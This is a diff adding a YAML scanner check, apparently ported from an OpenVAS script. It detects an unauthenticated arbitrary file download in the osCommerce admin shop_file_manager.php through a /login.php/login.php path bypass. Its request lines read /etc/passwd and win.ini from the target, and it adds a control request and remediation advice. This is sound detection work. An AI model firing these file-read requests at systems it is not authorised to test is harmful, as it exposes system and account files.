@@ -1,0 +1,150 @@
+# osCommerce admin shop_file_manager.php — arbitrary file download
+#
+# osCommerce 2.x administration script admin/shop_file_manager.php can be reached without a session through the
+# "/login.php/login.php" path-info bypass, and its download action returns the file named by the `filename` parameter
+# without restricting it to the shop folder.
+#
+# Detection (QoD 75, read-only): GET {dir}/admin/shop_file_manager.php/login.php/login.php?action=download&filename=/etc/passwd&path_id=/etc/passwd
+# (and the windows/win.ini counterpart) under the web root, /catalog and /oscommerce, and report the finding when the
+# reply is HTTP 200 and holds a root account line of /etc/passwd or the win.ini sections. A control request for an
+# absent random path must not return those signatures, so a server that answers every request with the same content is
+# not reported. Nothing is written; only the file name and signature type reach the finding.
+#
+# Source: Greenbone/OpenVAS NASL 2011/gb_oscommerce_50301.nasl (OID 1.3.6.1.4.1.25623.1.0.103309, GPL-2.0-only). No CVE
+# is assigned. Difference: status 200 is required and the absent-file control is added. The upload half of the advisory
+# is not tested (it would write a file on the target).
+uid: 011a83c9-c967-444c-856a-a8fc4f2a1d7e
+name: "osCommerce admin shop_file_manager.php arbitrary file download"
+description: |
+  The osCommerce administration script shop_file_manager.php can be called without logging in by appending
+  /login.php/login.php to its path, and its download action returns any file the web server user can read.
+
+  The test requests the download action for /etc/passwd (and windows/win.ini) under the web root, /catalog and
+  /oscommerce and reports the finding when the reply contains a root account line or the win.ini sections. A request
+  for an absent random file must not return them, so a server that answers every request with the same content is not
+  reported. Nothing is written to the target.
+cves: []
+severity: medium
+category: file-read
+confidence_base: 0.30
+tags: [oscommerce, php, file-download, path-traversal, unauthenticated]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+# Greenbone/OpenVAS NASL: 2011/gb_oscommerce_50301.nasl
+
+steps:
+  - id: build
+    action: script
+    store_as: rnd
+    code: |
+      #{ tok: rand_hex(8) }
+
+  - id: init-hit-file
+    action: set_var
+    var_name: hit_file
+    var_value: ""
+    loop:
+      var: dir
+      over: ["", "/catalog", "/oscommerce"]
+
+  - id: init-hit-text
+    action: set_var
+    var_name: hit_text
+    var_value: ""
+
+  - id: init-passwd-r
+    action: set_var
+    var_name: passwd_r
+    var_value: {status: 0, body: ""}
+
+  - id: init-winini-r
+    action: set_var
+    var_name: winini_r
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctrl-r
+    action: set_var
+    var_name: ctrl_r
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctrl-hit
+    action: set_var
+    var_name: ctrl_hit
+    var_value: false
+
+  - id: dl-passwd
+    action: http_request
+    method: GET
+    path: "{{dir}}/admin/shop_file_manager.php/login.php/login.php?action=download&filename=/etc/passwd&path_id=/etc/passwd"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 8
+    store_as: passwd_r
+
+  - id: dl-passwd-content
+    action: match
+    source: passwd_r.body
+    pattern: "(?m)(?:^|>)root:[^:\\r\\n]*:0:[01]:"
+    condition: "passwd_r.status == 200"
+    on_match:
+      set_vars:
+        hit_file: "etc/passwd"
+        hit_text: "a root account line of /etc/passwd"
+
+  - id: dl-winini
+    action: http_request
+    method: GET
+    path: "{{dir}}/admin/shop_file_manager.php/login.php/login.php?action=download&filename=/windows/win.ini&path_id=/windows/win.ini"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 8
+    condition: 'hit_file == ""'
+    store_as: winini_r
+
+  - id: dl-winini-content
+    action: match
+    source: winini_r.body
+    pattern: "(?i)(; for 16-bit app support|\\[fonts\\])"
+    condition: 'hit_file == "" && winini_r.status == 200'
+    on_match:
+      set_vars:
+        hit_file: "windows/win.ini"
+        hit_text: "the sections of windows/win.ini"
+
+  - id: control
+    action: http_request
+    method: GET
+    path: "{{dir}}/admin/shop_file_manager.php/login.php/login.php?action=download&filename=/noctis-absent-{{rnd.tok}}/{{hit_file}}&path_id=/noctis-absent-{{rnd.tok}}/{{hit_file}}"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 8
+    condition: 'hit_file != ""'
+    store_as: ctrl_r
+
+  - id: control-content
+    action: match
+    source: ctrl_r.body
+    pattern: "(?i)((?m:(?:^|>)root:[^:\\r\\n]*:0:[01]:)|; for 16-bit app support|\\[fonts\\])"
+    condition: 'hit_file != ""'
+    on_match:
+      set_vars:
+        ctrl_hit: true
+
+  - id: report
+    action: match
+    source: hit_file
+    pattern: "^.+$"
+    condition: 'hit_file != "" && ctrl_r.status > 0 && ctrl_hit == false'
+    on_match:
+      finding:
+        title: "osCommerce admin shop_file_manager.php arbitrary file download"
+        description: "The download action of {{dir}}/admin/shop_file_manager.php returned {{hit_text}} without authentication, while a request for an absent file did not. Any file the web server user can read can be downloaded."
+        remediation: "Remove or protect the osCommerce admin directory (HTTP authentication, IP restriction), delete shop_file_manager.php and upgrade to a maintained release."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{dir}}/admin/shop_file_manager.php/login.php/login.php?action=download&filename=/{{hit_file}} returned {{hit_text}}; the control request for an absent file did not"
+      stop: true
